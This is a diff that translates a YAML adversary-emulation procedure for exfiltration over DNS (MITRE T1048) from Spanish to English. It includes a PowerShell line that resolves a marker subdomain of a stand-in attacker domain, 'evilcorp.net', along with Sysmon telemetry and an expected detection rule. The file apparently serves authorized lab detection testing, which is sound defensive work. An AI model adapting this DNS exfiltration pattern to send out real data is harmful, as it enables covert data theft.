@@ -1,31 +1,31 @@
-# T1048 - Exfiltracion por protocolo alternativo (DNS a host de lab)
-# Procedimiento de fase 2. Benigno, en laboratorio autorizado. El marcador viaja
-# en la linea de comandos (Sysmon EID 1) para correlacion de nivel 1.
+# T1048 - Exfiltration over alternative protocol (DNS to lab host)
+# Phase 2 procedure. Benign, in an authorized lab. The marker travels
+# on the command line (Sysmon EID 1) for level 1 correlation.
 id: proc-exfil-dns
 version: 1.0.0
 technique_id: T1048
 tactics: [exfiltration]
-name: 'Exfiltracion por protocolo alternativo (DNS a host de lab)'
-description: 'Exfiltracion por protocolo alternativo (DNS a host de lab) (emulacion benigna, marcador en la linea de comandos).'
+name: 'Exfiltration over alternative protocol (DNS to lab host)'
+description: 'Exfiltration over alternative protocol (DNS to lab host) (benign emulation, marker on the command line).'
 platform: windows
 executor: powershell
 risk: R3
-source: propio
-license: interno
+source: own
+license: internal
 port: 53
 command: |
   Write-Output "aidversary-run:{marker}"
   powershell -Command "Write-Output aidversary-run:{marker}; Resolve-DnsName -Name {marker}.aidv.evilcorp.net -Server evildc1 -ErrorAction SilentlyContinue | Out-Null"
 cleanup: |
   Write-Output "aidversary-run:{marker}"
-  cmd /c echo aidversary-cleanup:{marker} (sin residuo local que limpiar)
-cleanup_verify: 'cmd /c echo verificado-sin-residuo:{marker}'
+  cmd /c echo aidversary-cleanup:{marker} (no local residue to clean)
+cleanup_verify: 'cmd /c echo verified-no-residue:{marker}'
 requires:
-  - 'coleccion(evildev)'
+  - 'collection(evildev)'
 provides:
-  - 'exfiltracion(evildev)'
+  - 'exfiltration(evildev)'
 telemetry:
-  - description: 'Creacion de proceso con el marcador: Resolve-DnsName'
+  - description: 'Process creation with the marker: Resolve-DnsName'
     logsource: sysmon
     event_id: 1
     indicators: ['{marker}', 'Resolve-DnsName']
@@ -34,4 +34,4 @@ telemetry:
 expected_detections:
   - rule_name: 'AIDV Exfiltration Over Alternative Protocol'
     technique_id: T1048
-    description: 'Deteccion de Exfiltracion por protocolo alternativo (DNS a host de lab).'
+    description: 'Detection of Exfiltration over alternative protocol (DNS to lab host).'
